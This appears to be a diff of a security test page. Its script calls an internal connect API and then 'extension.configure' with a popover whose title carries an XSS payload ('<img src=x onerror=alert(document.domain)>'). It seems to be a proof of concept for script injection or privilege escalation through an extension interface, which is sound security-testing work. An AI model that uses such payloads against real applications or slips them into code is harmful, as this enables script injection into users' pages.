@@ -16,9 +16,8 @@ function call(api,args){
 }
 (async function(){
   var reg=await call('.connect_api_client_v1',[]);
-  var c1=await call('extension.configure',[{type:'panel',title:'seed'}]);
-  var c2=await call('extension.configure',[{type:'panel',title:'<img src=x onerror=alert(document.domain)>'}]);
-  document.getElementById('out').textContent=JSON.stringify({c1:c1,c2:c2});
+  var c1=await call('extension.configure',[{type:'popover',id:'agenttest-pop-1',title:'<img src=x onerror=alert(document.domain)>',url:'https://example.com/'}]);
+  document.getElementById('out').textContent=JSON.stringify({c1:c1});
   document.title='escalated';
 })();
 </script>
